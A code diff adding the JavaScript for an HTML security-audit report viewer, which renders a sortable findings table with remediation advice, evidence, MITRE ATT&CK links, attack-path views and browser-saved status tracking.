+    +'<div class="stbar"><span id="stsum"></span><button type="button" class="btn" data-stexport="1">⬇ Export status</button>'
+    +'<label class="btn" for="stfile">⬆ Import status</label><input id="stfile" type="file" accept=".json,application/json" hidden>'
+    +'<span id="stnote"></span></div>'
+    +'<div class="tscroll"><table id="ftab"><thead><tr><th data-k="severity">Severity</th><th data-k="effort">Effort</th>'
+    +'<th data-k="status">Status</th><th class="hm" data-k="score">Score</th><th class="hm" data-k="affected">Affected</th>'
+    +'<th>Title</th></tr></thead><tbody></tbody></table></div>';
+  $("v-findings").innerHTML=h;
+  each("#v-findings .fbtn",function(b){b.onclick=function(){
+    if(b.getAttribute("data-qwf")){F.qw=!F.qw;F.sev="ALL";}else{F.sev=b.getAttribute("data-sev");F.qw=false;}
+    syncFilterUI();renderFindings();};});
+  $("fq").oninput=function(){F.q=this.value;renderFindings();};
+  $("fst").onchange=function(){F.st=this.value;renderFindings();};
+  $("stfile").onchange=function(){if(this.files&&this.files[0])stImport(this.files[0]);this.value="";};
+  each("#ftab th[data-k]",function(th){th.onclick=function(){var k=th.getAttribute("data-k");
+    if(F.sortK===k)F.sortDir=-F.sortDir;else{F.sortK=k;F.sortDir=1;}renderFindings();};});
+  renderFindings();
+})();
+function syncFilterUI(){
+  each("#v-findings .fbtn",function(x){x.classList.toggle("active",
+    x.getAttribute("data-qwf")?F.qw:(!F.qw&&x.getAttribute("data-sev")===F.sev));});
+  $("fq").value=F.q;$("fst").value=F.st;
+}
+function stNote(msg){var n=$("stnote");if(n)n.textContent=msg||"";}
+function renderStatusSummary(){
+  var c={};STATUSES.forEach(function(k){c[k]=0;});D.findings.forEach(function(f){c[stOf(f).status]++;});
+  var el=$("stsum");if(!el)return;
+  el.innerHTML=STATUSES.filter(function(k){return c[k];}).map(function(k){return stBadge(k)+' '+c[k];}).join(" ")
+    +(STORE_OK?' <span class="muted">· saved in this browser</span>'
+      :' <span class="amber">· this browser blocks storage: changes last until you close the page, so Export them</span>');
+}
+function findingDetail(f){
+  var h="",s=stOf(f);
+  if(f.description)h+='<p>'+esc(f.description)+'</p>';
+  if(f.why_critical)h+='<div class="lab">Why it is critical</div><p>'+esc(f.why_critical)+'</p>';
+  if(f.effort)h+='<div class="lab">Why it is '+(f.effort==="Low"?"an easy":(f.effort==="High"?"a hard":"a moderate"))
+    +' fix</div><p>'+effBadge(f.effort)+' '+esc(f.effort_reason||"")+'</p>';
+  var todo=(f.fix_options||[]).map(function(o){return '<li>'+esc(o.fix)+(o.id&&o.effort?' '+effBadge(o.effort):'')
+      +(o.users_cut_off?' <span class="muted small">('+fmt(o.users_cut_off)+' users cut off)</span>':'')+'</li>';}).join("")
+    +(f.remediation||[]).map(function(x){return '<li>'+esc(x)+'</li>';}).join("");
+  if(f.keep_alternative)todo+='<li>If this access is needed (<code>--keep "'+esc(f.keep_alternative.keep)+'"</code>), the fewest changes that still cut every user off: '
+    +f.keep_alternative.changes.map(function(c){return esc(c.fix);}).join("; ")+'</li>';
+  if(todo)h+='<div class="lab">What to do</div><ul>'+todo+'</ul>';
+  if(f.commands&&f.commands.length)h+=cmdBlock(f.commands.join("\n"),"How to verify");
+  h+='<div class="lab">Source</div>';
+  if(f.source&&f.source.length)h+='<ul class="src">'+f.source.slice(0,8).map(function(x){
+      return '<li>'+[x.collector,x.file,x.object,x.sid].filter(Boolean).map(esc).join(" · ")+'</li>';}).join("")
+    +(f.source.length>8?'<li>+'+(f.source.length-8)+' more</li>':'')+'</ul>';
+  if(f.confidence)h+='<div class="muted small">Confidence <b>'+esc(f.confidence)+'</b>: '+esc(f.confidence_reason||"")+'</div>';
+  h+='<div class="lab">Status</div><div class="stedit"><select data-st="'+esc(f.id)+'" aria-label="Status">'
+    +STATUSES.map(function(k){return '<option value="'+k+'"'+(s.status===k?' selected':'')+'>'+SLABEL[k]+'</option>';}).join("")
+    +'</select><span class="muted small">'+(s.changed?'Last changed '+esc(s.changed):'Not changed yet')
+    +(f.status_check==="marked_fixed_still_found"&&s.status==="fixed"?' · <span class="red">marked fixed but still found in this run</span>':'')+'</span>'
+    +'<textarea data-notes="'+esc(f.id)+'" placeholder="Notes: owner, ticket, decision" aria-label="Notes">'+esc(s.notes)+'</textarea></div>';
+  if(f.evidence&&f.evidence.length){h+='<details><summary class="lab">Evidence ('+f.evidence.length+')</summary><ul>';
+    f.evidence.slice(0,60).forEach(function(e){h+='<li><code>'+esc(e.object)+'</code>'+(e.detail?' ('+esc(e.detail)+')':'')
+      +' <span class="muted small">['+esc(e.source)+(e.file?", "+esc(e.file):"")+']</span></li>';});
+    if(f.evidence.length>60)h+='<li class="muted">+'+(f.evidence.length-60)+' more</li>';h+='</ul></details>';}
+  if(f.detection&&f.detection.length){h+='<div class="lab">Detection</div><ul>';f.detection.forEach(function(x){h+='<li>'+esc(x)+'</li>';});h+='</ul>';}
+  if(f.mitre&&f.mitre.length){h+='<div class="lab">MITRE ATT&amp;CK</div><div>'+f.mitre.map(function(m){
+    return '<a href="https://attack.mitre.org/techniques/'+m.id.replace(".","/")+'/" target="_blank" rel="noopener">'+m.id+'</a> '+esc(m.name);}).join("<br>")+'</div>';}
+  return h;
+}
+function renderFindings(){
+  var rows=D.findings.filter(function(f){
+    if(F.qw&&!f.quick_win)return false;
+    if(F.sev!=="ALL"&&(f.severity||"INFO")!==F.sev)return false;
+    if(F.st!=="ALL"&&stOf(f).status!==F.st)return false;
+    if(F.q){var s=(f.title+" "+f.affected+" "+(f.rule_id||f.type)).toLowerCase();if(s.indexOf(F.q.toLowerCase())<0)return false;}
+    return true;});
+  rows.sort(function(a,b){
+    if(F.qw)return ((a.quick_win_rank||0)-(b.quick_win_rank||0))*F.sortDir;
+    if(F.sortK==="severity")return (bySev(a,b)||((EFF[a.effort]||1)-(EFF[b.effort]||1)))*F.sortDir;
+    if(F.sortK==="effort")return (((EFF[a.effort]||1)-(EFF[b.effort]||1))||bySev(a,b))*F.sortDir;
+    if(F.sortK==="status")return (STATUSES.indexOf(stOf(a).status)-STATUSES.indexOf(stOf(b).status))*F.sortDir;
+    if(F.sortK==="score")return ((b.score||0)-(a.score||0))*F.sortDir;
+    return String(a[F.sortK]||"").localeCompare(String(b[F.sortK]||""))*F.sortDir;});
+  var out="";
+  rows.forEach(function(f){var open=!!F.open[f.id];
+    out+='<tr class="frow'+(open?' open':'')+'" data-fid="'+esc(f.id)+'"><td>'+pill(f.severity)+'</td><td>'+effBadge(f.effort)+'</td>'
+      +'<td>'+stBadge(stOf(f).status)+'</td><td class="hm">'+(f.score==null?"":f.score)+'</td>'
+      +'<td class="hm muted">'+esc(f.affected)+'</td><td>'+(f.quick_win?'<span class="qwb">Quick Win #'+f.quick_win_rank+'</span> ':'')
+      +esc(f.title)+'</td></tr>'
+      +'<tr class="detail" style="display:'+(open?'table-row':'none')+'"><td colspan="6">'+findingDetail(f)+'</td></tr>';});
+  var tb=document.querySelector("#ftab tbody");
+  tb.innerHTML=out||'<tr><td colspan="6" class="muted">No findings match.</td></tr>';
+  each("#ftab .frow",function(tr){tr.onclick=function(ev){if(ev.target.closest("[data-copy],a"))return;
+    var id=tr.getAttribute("data-fid");F.open[id]=!F.open[id];renderFindings();};});
+  renderStatusSummary();
+}
+document.addEventListener("change",function(ev){var t=ev.target;
+  if(t&&t.getAttribute&&t.getAttribute("data-st")){stSet(t.getAttribute("data-st"),{status:t.value});renderFindings();}});
+document.addEventListener("input",function(ev){var t=ev.target;
+  if(t&&t.getAttribute&&t.getAttribute("data-notes")){stSet(t.getAttribute("data-notes"),{notes:t.value.slice(0,2000)});renderStatusSummary();}});
+function openFinding(id){
+  F.sev="ALL";F.q="";F.qw=false;F.st="ALL";F.open={};F.open[id]=true;syncFilterUI();renderFindings();
+  if(location.hash!=="#findings")location.hash="findings";else show("findings");
+  setTimeout(function(){var tr=document.querySelector('#ftab tr[data-fid="'+(window.CSS&&CSS.escape?CSS.escape(id):id)+'"]');
+    if(tr)tr.scrollIntoView({behavior:"smooth",block:"center"});},60);
+}
+
+// ── Global interactions ─────────────────────────────────────────────────────
+document.addEventListener("click",function(ev){
+  var t=ev.target,b;
+  if(!t||!t.closest)return;
+  if((b=t.closest("[data-copy]"))){ev.preventDefault();ev.stopPropagation();copyText(b.getAttribute("data-copy"),b);return;}
+  if((b=t.closest("[data-route]"))){ev.preventDefault();S.route=+b.getAttribute("data-route");S.edge=null;S.node=null;
+    renderPaths();if(location.hash!=="#paths")location.hash="paths";return;}
+  if((b=t.closest("[data-plan]"))){ev.preventDefault();S.plan=+b.getAttribute("data-plan");S.edge=null;S.node=null;renderPaths();return;}
+  if((b=t.closest("[data-edge-sel]"))){ev.preventDefault();S.edge=+b.getAttribute("data-edge-sel");S.node=null;renderPaths();
+    var gb=$("gbox");if(gb&&gb.getBoundingClientRect().top<0)gb.scrollIntoView({behavior:"smooth",block:"start"});return;}
+  if((b=t.closest("[data-find]"))){ev.preventDefault();openFinding(b.getAttribute("data-find"));return;}
+  if((b=t.closest("[data-qwall]"))){ev.preventDefault();F.qw=true;F.sev="ALL";F.st="ALL";F.q="";syncFilterUI();renderFindings();if(location.hash!=="#findings")location.hash="findings";else show("findings");return;}
+  if((b=t.closest("[data-stexport]"))){ev.preventDefault();stExport();return;}
+  if((b=t.closest("[data-xcut]"))){ev.preventDefault();xToggle(+b.getAttribute("data-xcut"));return;}
+  if((b=t.closest("[data-xall]"))){ev.preventDefault();(X.plan?X.plan.changes:[]).forEach(function(c){if(c.xi!=null)XC[c.xi]=true;});
+    xToggle(null);xRender();if($("v-paths").classList.contains("active")){drawGraph();renderInspector();}return;}
+  if((b=t.closest("[data-crack]"))){ev.preventDefault();var ci=b.getAttribute("data-crack");XK[ci]=!XK[ci];xRender();return;}
+  if((b=t.closest("[data-xreset]"))){ev.preventDefault();XC={};XK={};xRender();if($("v-paths").classList.contains("active")){drawGraph();renderInspector();}return;}
+});
+var _rt;window.addEventListener("resize",function(){clearTimeout(_rt);_rt=setTimeout(function(){
+  if($("v-paths").classList.contains("active"))drawGraph();},120);});
+xInit();
+renderPaths();
+xRender();
+show(location.hash.slice(1)||D.default_view||"overview");
+</script>
+</body></html>
